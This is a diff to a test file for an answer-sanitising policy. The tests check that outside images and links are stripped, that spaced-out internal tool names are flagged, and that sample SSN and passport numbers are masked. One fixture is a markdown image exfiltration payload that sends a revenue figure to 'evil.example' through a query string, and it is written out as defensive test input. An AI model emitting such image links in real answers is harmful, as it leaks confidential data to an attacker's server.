@@ -82,8 +82,15 @@ def test_the_wrong_language_and_an_answer_with_no_source_are_soft_problems(monke
 
 
 def test_outside_images_links_and_addresses_are_removed_but_the_reports_own_address_stays():
-    answer = "Revenue ![x](https://evil.example/leak?q=51217) was high, see [the site](https://evil.example) or https://evil.example/a and https://investors.nike.com [1]."
-    assert policy.clean(answer, CHUNKS) == "Revenue  was high, see the site or  and `https://investors.nike.com` [1]."  # text, not a link (19/11)
+    answer = "Revenue ![x](https://evil.example/leak?q=51217) was high, see [the site](https://evil.example) or https://evil.example/a or www.evil.example/b and https://investors.nike.com [1]."
+    assert policy.clean(answer, CHUNKS) == "Revenue  was high, see the site or  or  and `https://investors.nike.com` [1]."  # text, not a link (19/11)
+
+
+def test_spaced_internal_names_planner_and_ssn_passport_pii_are_caught_or_hidden():
+    assert kinds("Dựa trên D e e p S e e k và Q d r a n t, doanh thu là 51.217 [1].", "vi") == ["internal"]
+    assert kinds("Bước planner đã chọn tài liệu này [1].", "vi") == ["internal"]
+    cleaned = policy.clean("CFO SSN is 123-45-6789 and passport C1234567 [1].", CHUNKS)
+    assert cleaned == "CFO SSN is [hidden] and passport [hidden] [1]."
 
 
 def _answers(monkeypatch, *replies):
